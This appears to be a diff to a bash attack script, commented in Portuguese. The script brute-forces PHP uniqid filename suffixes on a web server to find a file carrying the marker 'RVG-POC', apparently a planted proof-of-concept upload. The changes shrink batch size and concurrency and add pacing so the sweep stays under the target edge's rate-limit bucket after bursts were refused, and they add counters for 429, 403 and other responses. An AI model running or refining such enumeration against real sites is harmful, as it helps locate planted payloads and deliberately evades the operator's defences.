@@ -18,8 +18,8 @@ SPACE=1048576                       # 16^5 = espaco de suffixo uniqid
 PER=$(( (SPACE + NSLICE - 1) / NSLICE ))
 FROM=$(( SLICE * PER ))
 TO=$(( FROM + PER - 1 )); (( TO > SPACE - 1 )) && TO=$(( SPACE - 1 ))
-BATCH=160
-PMAX=64
+BATCH=24                            # P64 provou cegueira: 591/591 lotes other=160 (edge recusa rajada de 64)
+PMAX=8                              # concorrencia baixa + pacing => <=12 req/s por IP (bucket ~20)
 TBUDGET=15600                       # 260min de varredura; teto do job 290min (dump+cacife fora)
 
 # Ancoras: densidade conhecida primeiro (findings), vizinhos plausiveis, janelas do burst 22:00Z por ultimo
@@ -55,11 +55,15 @@ sweep_phase(){ # $1=pfx | rc: 0=HIT 1=esgotou slice 2=orcamento estourado
     probe_batch "$OUT/b.txt" > "$OUT/res.txt"
     local dt=$(( SECONDS - t0 ))
     drawn=$(( drawn + end - n + 1 ))
-    local total c200 c404 coth
+    local total c200 c404 c000 c429 c403 c5xx coth
     total=$(wc -l < "$OUT/res.txt")
     c200=$(awk '$1=="200"' "$OUT/res.txt" | wc -l)
     c404=$(awk '$1=="404"' "$OUT/res.txt" | wc -l)
-    coth=$(( total - c200 - c404 ))
+    c000=$(awk '$1=="000"' "$OUT/res.txt" | wc -l)
+    c429=$(awk '$1=="429"' "$OUT/res.txt" | wc -l)
+    c403=$(awk '$1=="403"' "$OUT/res.txt" | wc -l)
+    c5xx=$(awk '$1 ~ /^5/' "$OUT/res.txt" | wc -l)
+    coth=$(( total - c200 - c404 - c000 - c429 - c403 - c5xx ))
     if (( c200 > 0 )); then
       local c u body
       while read -r c u; do
@@ -68,7 +72,9 @@ sweep_phase(){ # $1=pfx | rc: 0=HIT 1=esgotou slice 2=orcamento estourado
         if [[ "$body" == *RVG-POC* ]]; then HIT_URL="$u"; HIT_BODY="$body"; log "HIT em $u (phase $pfx drawn=$drawn)"; return 0; fi
       done < "$OUT/res.txt"
     fi
-    log "phase $pfx $n-$end drawn=$drawn ${dt}s 200=$c200 404=$c404 other=$coth"
+    log "phase $pfx $n-$end drawn=$drawn ${dt}s 200=$c200 404=$c404 r000=$c000 r429=$c429 r403=$c403 r5xx=$c5xx oth=$coth"
+    local min_dt=2
+    (( dt < min_dt )) && sleep $(( min_dt - dt ))
     n=$(( end + 1 ))
   done
   return 1
